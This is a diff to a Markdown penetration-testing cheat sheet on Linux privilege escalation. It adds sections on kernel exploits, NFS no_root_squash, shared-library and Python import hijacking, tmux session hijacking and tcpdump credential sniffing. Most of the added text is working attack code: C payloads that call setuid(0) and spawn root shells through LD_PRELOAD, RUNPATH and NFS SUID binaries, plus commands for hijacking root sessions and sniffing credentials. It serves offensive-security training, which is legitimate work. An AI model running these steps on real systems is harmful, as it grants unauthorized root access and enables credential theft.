@@ -8,8 +8,8 @@ category: Local root on Linux
 platforms: [linux]
 services: []
 ports: []
-tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace, lxd, docker, groups, ld-preload, kubernetes, kubelet, docker-socket, container-escape, logrotate, race-condition, symlink]
-attack: [T1548.001, T1068, T1053.003, T1574.007, T1552.001, T1083, T1548.003, T1611, T1610, T1613]
+tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace, lxd, docker, groups, ld-preload, kubernetes, kubelet, docker-socket, container-escape, logrotate, race-condition, symlink, nfs, shared-object, runpath, python-hijacking, pythonpath, tmux, traffic-capture]
+attack: [T1548.001, T1068, T1053.003, T1574.007, T1552.001, T1083, T1548.003, T1611, T1610, T1613, T1574.006, T1040]
 summary: The checks that turn a user shell into root: sudo rights, SUID binaries, cron jobs, capabilities, writable files and PATH. Run the enumeration, then exploit the one good finding.
 references:
   - GTFOBins | https://gtfobins.github.io/
@@ -144,7 +144,7 @@ sudo tcpdump -ln -i eth0 -w /dev/null -W 1 -G 1 -z /tmp/.x -Z root   # fires /tm
 
 - **A relative path in the rule** — if the rule names `cat` not `/bin/cat`, combine it with **PATH abuse** (below): drop a malicious `cat` in a directory you control, then run the sudo command.
 
-Check `env_keep` in the `sudo -l` header too: if `LD_PRELOAD` or `LD_LIBRARY_PATH` survives, compile a shared object with a `setuid(0)` constructor and `sudo LD_PRELOAD=/tmp/x.so <allowed-cmd>` loads your code as root. Always give binaries their absolute path in sudoers and grant rights sparingly — the opposite is what you are hunting for.
+Check `env_keep` in the `sudo -l` header too: if `LD_PRELOAD` or `LD_LIBRARY_PATH` survives, you can load your own shared object into an allowed command — see **Shared library hijacking**. Likewise a `python3` sudo rule hands you **Python library hijacking**. Always give binaries their absolute path in sudoers and grant rights sparingly — the opposite is what you are hunting for.
 
 ## SUID/SGID and capabilities, in depth
 
@@ -301,6 +301,91 @@ cp access.log.1 access.log              # trigger a rotation (or: echo x >> acce
 ```
 
 By default logrotten lands the payload in `/etc/bash_completion.d/`, which root's shell sources on the next login — so wait for `Done!`, let a root session fire it, then `/tmp/bash -p` for a root shell. Tune `-s <secs>` (sleep before writing) and raise priority with `nice -n -20` if the race is tight; it is harder to win inside a container or on LVM, so retry.
+
+## Kernel exploits
+
+An out-of-date kernel is sometimes the simplest root: a public PoC you download, compile and run. Fingerprint the kernel and distro, then search — but treat this as a **last resort**, because a failed kernel exploit can panic the box.
+
+```bash
+uname -a; cat /etc/os-release           # kernel release + distro -> the search terms
+searchsploit linux kernel <version>     # or Google "<kernel version> exploit"
+```
+
+Dirty COW (CVE-2016-5195) and DirtyPipe (CVE-2022-0847) are the famous write-primitive examples; [linux-exploit-suggester](/cpts/#tool-linux-exploit-suggester) maps a kernel to candidate exploits. Compile on a matching kernel where you can (`gcc exploit.c -o x`), confirm the version really is in range, and exhaust the configuration wins above first.
+
+## NFS no_root_squash
+
+An NFS export shared with `no_root_squash` trusts a *remote* root user as local root — so from a box where you are root (your attack VM), write a root-owned SUID binary onto the share, then run it as your low-priv user on the target:
+
+```bash
+showmount -e TARGET                     # list exports; also read /etc/exports (look for no_root_squash)
+# on your attack box, as root:
+printf 'int main(){setuid(0);setgid(0);system("/bin/bash");}' > s.c && gcc s.c -o shell
+mount -t nfs TARGET:/var/nfs/general /mnt && cp shell /mnt && chmod u+s /mnt/shell
+# back on the target, as the low-priv user:
+/var/nfs/general/shell -p               # SUID-root binary on the share -> root shell
+```
+
+`root_squash` (the safe default) remaps remote root to `nobody` and defeats this — `no_root_squash` is the misconfiguration you are hunting for.
+
+## Shared library hijacking
+
+A dynamically linked binary loads `.so` libraries at run time; control one that a *privileged* binary loads and your code runs with its privileges. `ldd <binary>` lists what it loads. Three angles:
+
+- **`LD_PRELOAD` via sudo** — if `sudo -l` shows `env_keep+=LD_PRELOAD`, a shared object with an `_init()` that drops a shell loads before any allowed command, even a non-GTFOBins one like `apache2 restart`:
+
+```bash
+echo 'void _init(){unsetenv("LD_PRELOAD");setgid(0);setuid(0);system("/bin/bash");}' > r.c
+gcc -fPIC -shared -o /tmp/r.so r.c -nostartfiles
+sudo LD_PRELOAD=/tmp/r.so /usr/sbin/apache2 restart     # -> root shell
+```
+
+- **Writable `RUNPATH` (shared-object hijack)** — a SUID binary that loads a non-standard library from a writable directory. `readelf -d ./bin | grep PATH` shows the `RUNPATH`; find the symbol it needs (run it and read the `undefined symbol` error), then compile a `.so` exporting that function:
+
+```bash
+ldd ./payroll; readelf -d ./payroll | grep PATH        # libshared.so => /development (world-writable)
+echo 'void dbquery(){setuid(0);system("/bin/sh -p");}' > s.c   # dbquery = the undefined symbol
+gcc s.c -fPIC -shared -o /development/libshared.so && ./payroll   # -> root shell
+```
+
+- **`LD_LIBRARY_PATH`** — if sudo keeps it, point it at a directory holding your malicious copy of a library the command needs.
+
+## Python library hijacking
+
+When you can run a Python script as root (`sudo -l` shows `… python3 /path/script.py`), you do not need to write the script — redirect one of its `import`s to code you control. Three routes:
+
+- **Writable module** — the file a function comes from is world-writable; insert `import os; os.system('...')` at the top of the imported function:
+
+```bash
+grep -rn "def virtual_memory" /usr/local/lib/python3*/dist-packages/psutil/   # locate the function's file
+ls -l /usr/local/lib/python3.8/dist-packages/psutil/__init__.py              # is it writable by you?
+```
+
+- **Search-path hijack** — `python3 -c 'import sys;print("\n".join(sys.path))'` lists import dirs by priority; if a *higher*-priority dir is writable, drop a `psutil.py` there with a matching `virtual_memory()` and it shadows the real module.
+- **`PYTHONPATH` via sudo SETENV** — if `sudo -l` shows `SETENV: … /usr/bin/python3`, point the import path at your own module: `sudo PYTHONPATH=/tmp /usr/bin/python3 /path/script.py`.
+
+Linux ignores the SUID bit on interpreted scripts, so a SUID `.py` alone grants nothing — the escalation is the `sudo` right on the interpreter.
+
+## Hijacking a tmux or screen session
+
+A terminal multiplexer left running as root with a group-accessible socket is a free root shell: anyone in the socket's group can attach to the live session. Find the process, check the socket's group, and confirm you are in it:
+
+```bash
+ps aux | grep -E 'tmux|screen'          # a root-owned multiplexer?
+ls -la /shareds                         # srw-rw---- root devs  <- attachable if you are in "devs"
+id                                      # ... are you in that group?
+tmux -S /shareds                        # attach -> you are in root's session   (screen: screen -x root/<sock>)
+```
+
+## Passive traffic capture
+
+If `tcpdump` is present (sometimes via a capability or a sudo rule), sniff the wire for credentials the host sends in the clear — HTTP/FTP/POP/IMAP/telnet/SMTP logins, SNMP community strings, even Net-NTLMv2/Kerberos hashes to crack offline. Pull the credentials out of the capture with [net-creds](https://github.com/DanMcInerney/net-creds) or PCredz:
+
+```bash
+tcpdump -i any -w /tmp/cap.pcap         # capture (see packet capture); then: net-creds -p /tmp/cap.pcap
+```
+
+See [packet capture](/cpts/#tool-packet-capture) for the capture mechanics and filters.
 
 ## Escaping a restricted shell
 
